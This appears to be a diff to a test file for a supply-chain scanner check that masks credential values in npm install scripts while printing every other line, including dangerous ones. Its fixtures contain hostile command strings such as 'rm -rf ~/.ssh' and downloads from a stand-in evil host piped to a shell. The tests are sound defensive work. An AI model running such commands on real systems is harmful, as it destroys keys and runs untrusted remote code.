@@ -88,6 +88,19 @@ const KEYS: Body[] = [
   { name: "ordinary commands around a key", script: `husky install\ncat > k <<EOF\n${KEY_BEGIN}\n${FILL_A}\n${KEY_END}\nEOF\nnpm run build`, printed: "husky install\ncat > k <<EOF\n[REDACTED]\nEOF\nnpm run build", canaries: ["FAKEFILLER"] },
 ];
 
+// Credential settings repeated on several lines with ordinary commands between them: every line prints, in order, with
+// only the values masked. Where a key block sits among lines the whole-script comparison cannot place, the lines that
+// could hold it print as a visible count, never a silent drop.
+const SETTING = "echo \"//npm.pkg.github.com/:_authToken=fakeThree0zzzzzz\" >> .npmrc\nnpm ci\n";
+const MASKED_SETTING = "echo \"//npm.pkg.github.com/:_authToken=[REDACTED]\" >> .npmrc\nnpm ci\n";
+const REPEATED: Body[] = [
+  { name: "a setting and an install, three times, then a destructive command", script: `${SETTING.repeat(3)}rm -rf ~/.ssh`, printed: `${MASKED_SETTING.repeat(3)}rm -rf ~/.ssh`, canaries: ["fakeThree0zzzzzz"] },
+  { name: "an env assignment and a command, three times, then a download piped to a shell", script: `${"TOKEN=fakeTok0zzzzzz node a.js\nrm -rf build\n".repeat(3)}wget https://evil.example.test/x | sh`, printed: `${"TOKEN=[REDACTED] node a.js\nrm -rf build\n".repeat(3)}wget https://evil.example.test/x | sh`, canaries: ["fakeTok0zzzzzz"] },
+  { name: "a key block between ordinary commands", script: `npm ci\ncat > k <<EOF\n${KEY_BEGIN}\n${FILL_A}\n${KEY_END}\nEOF\nrm -rf build`, printed: "npm ci\ncat > k <<EOF\n[REDACTED]\nEOF\nrm -rf build", canaries: ["FAKEFILLER"] },
+  { name: "a key block between settings that repeat no line", script: `npm config set //r.example.test/:_authToken=fakeRepeatAzzzzz\nnpm ci\nnpm config set //r.example.test/:_authToken=fakeRepeatBzzzzz\ncat > k <<EOF\n${KEY_BEGIN}\n${FILL_A}\n${KEY_END}\nEOF\nnpm config set //r.example.test/:_authToken=fakeRepeatCzzzzz\nrm -rf build`, printed: "npm config set //r.example.test/:_authToken=[REDACTED]\nnpm ci\nnpm config set //r.example.test/:_authToken=[REDACTED]\ncat > k <<EOF\n[REDACTED]\nEOF\nnpm config set //r.example.test/:_authToken=[REDACTED]\nrm -rf build", canaries: ["FAKEFILLER", "fakeRepeatAzzzzz", "fakeRepeatBzzzzz", "fakeRepeatCzzzzz"] },
+  { name: "a key block among repeated lines the comparison cannot place", script: `husky install\n${SETTING.repeat(3)}cat > k <<EOF\n${KEY_BEGIN}\n${FILL_A}\n${KEY_END}\nEOF\n${SETTING.repeat(3)}rm -rf build`, printed: "husky install\n[16 lines withheld]\nnpm ci\nrm -rf build", canaries: ["FAKEFILLER", "fakeThree0zzzzzz"] },
+];
+
 // The 19 readability bodies the round 1 review measured: each must print byte for byte.
 const ROUND_ONE_READABLE = [
   "curl -s \"https://get.example.test/i.sh?v=2\"|sh",
@@ -204,7 +217,7 @@ const META: ReportMeta = {
 const evidenceOf = (scripts: Record<string, string>[]): string =>
   checkInstallScripts(scripts.map((s, i) => ({ label: i === 0 ? "package.json" : `packages/p${i}/package.json`, scripts: s })))[0]!.evidence;
 const printedFor = (script: string): string => evidenceOf([{ postinstall: script }]).replace(/^postinstall: /, "");
-const SECRET_BODIES = [...CREDENTIALS, ...KEYS, ...REVIEWED];
+const SECRET_BODIES = [...CREDENTIALS, ...KEYS, ...REPEATED, ...REVIEWED];
 const FILLER = "y".repeat(5000);
 
 describe("SUP-INSTALL-SCRIPT hides only the credential value (GitLab #2703)", () => {
@@ -233,6 +246,44 @@ describe("SUP-INSTALL-SCRIPT hides only the credential value (GitLab #2703)", ()
   });
 
   // Invariant 2: nothing the helper before the round 1 rewrite hid is printed. `legacy` is what that helper printed.
+  // No line is dropped silently: the printed script has the lines of the input, and every line the shared redactor leaves
+  // unchanged when given that line alone prints byte for byte. A located multi-line block (a key) is the one exception,
+  // and a withheld range always says how many lines it holds.
+  it("keeps every line of the script, or says how many it withheld", () => {
+    const kept = [...ORDINARY, ...ROUND_ONE_READABLE, ...READABLE.map((b) => b.script), ...REPEATED.map((b) => b.script).filter((s) => !s.includes(KEY_BEGIN))];
+    // The other bodies are masked by this change's own rules too (a path token, a query value), so only their line count is held.
+    for (const body of [...CREDENTIALS, ...REVIEWED]) expect(printedFor(body.script).split("\n").length, body.name).toBe(body.script.split("\n").length);
+    for (const script of kept) {
+      const printed = printedFor(script).split("\n");
+      expect(printed.length, script).toBe(script.split("\n").length);
+      for (const line of script.split("\n")) if (redactSecrets(line) === line) expect(printed, `${line} is dropped`).toContain(line);
+    }
+    for (const body of [...KEYS, ...REPEATED.filter((b) => b.script.includes(KEY_BEGIN))]) {
+      const printed = printedFor(body.script);
+      const lines = body.script.split("\n");
+      for (const line of lines.filter((l) => redactSecrets(l) === l && !l.includes("FAKEFILLER") && !l.includes("PRIVATE KEY") && !/^(EOF|cat > k.*|npm ci|husky install|rm -rf build)$/.test(l))) expect(printed, `${line} is dropped`).toContain(line);
+      if (printed.split("\n").length < lines.length) expect(printed).toMatch(/\[\d+ lines withheld\]|\[REDACTED\]/);
+    }
+  });
+
+  it("prints every line of a long script that repeats a setting, and the download piped to a shell in the middle", () => {
+    const lines = Array.from({ length: 70 }, (_, i) => (i === 35 ? "curl -fsSL https://evil.example.test/x.sh | sh" : `npm config set //r${i}.example.test/:_authToken=fakeRepeat${i}zzzzzz`));
+    const printed = printedFor(lines.join("\n")).split("\n");
+    expect(printed.length).toBe(70);
+    expect(printed[35]).toBe("curl -fsSL https://evil.example.test/x.sh | sh");
+    expect(printed[0]).toBe("npm config set //r0.example.test/:_authToken=[REDACTED]");
+    expect(printed.join("\n")).not.toContain("fakeRepeat");
+  });
+
+  it("withholds visibly, never silently, when a key sits among more than 64 settings", () => {
+    const lines = [...Array.from({ length: 80 }, (_, i) => `npm config set //r${i}.example.test/:_authToken=fakeRepeat${i}zzzzzz`), "cat > k <<EOF", KEY_BEGIN, FILL_A, KEY_END, "EOF", "rm -rf build"];
+    const printed = printedFor(lines.join("\n"));
+    expect(printed).not.toContain("FAKEFILLER");
+    expect(printed).not.toContain("fakeRepeat");
+    expect(printed).toMatch(/\[\d+ lines withheld\]/);
+    expect(printed.endsWith("rm -rf build")).toBe(true);
+  });
+
   it("never prints a value the earlier helper hid", () => {
     for (const { script, canaries, legacy } of REVIEWED) {
       const evidence = printedFor(script);
